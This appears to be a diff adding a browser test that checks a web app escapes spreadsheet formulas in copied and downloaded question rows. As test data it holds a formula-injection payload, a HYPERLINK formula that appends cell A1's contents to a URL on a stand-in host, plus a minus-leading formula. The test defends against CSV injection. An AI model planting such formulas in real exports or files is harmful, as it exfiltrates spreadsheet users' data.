@@ -1455,3 +1455,22 @@ const flow = (name, hash, run, o = {}) =>
       A.equal(await p.evaluate(() => App.S.at.name), 'home')
     })
 })
+  flow('rows copied for a sheet start no formula there, as in the download', 'questions', async (p) => {
+    const rows = await p.evaluate(async () => {
+      const mk = (n, q) => ({ id: 'QST-990' + n, type: 'question', values: { Question: q, Topic: 'Valuation' }, from: {} }),
+        out = {}
+      App.take({ ...App.D, records: [mk(1, '=HYPERLINK("https://sheet.example/?"&A1,"Answer")'), mk(2, '-2+3'), mk(3, 'What is a DCF?')] })
+      App.render()
+      Object.defineProperty(navigator, 'clipboard', { value: { writeText: async (t) => (out.copy = t) } })
+      App.acts.copyall()
+      URL.createObjectURL = (b) => ((out.file = b.text()), 'blob:none')
+      HTMLAnchorElement.prototype.click = () => {}
+      PreviewData.preview = false
+      App.acts.download()
+      PreviewData.preview = true
+      return { copy: out.copy.split('\n').slice(1).map((l) => l.split('\t')[0]).sort(), file: await out.file }
+    })
+    A.deepEqual(rows.copy, [`'-2+3`, `'=HYPERLINK("https://sheet.example/?"&A1,"Answer")`, 'What is a DCF?'])
+    A.match(rows.file, /^'-2\+3,/m)
+    A.match(rows.file, /^"'=HYPERLINK/m)
+  })
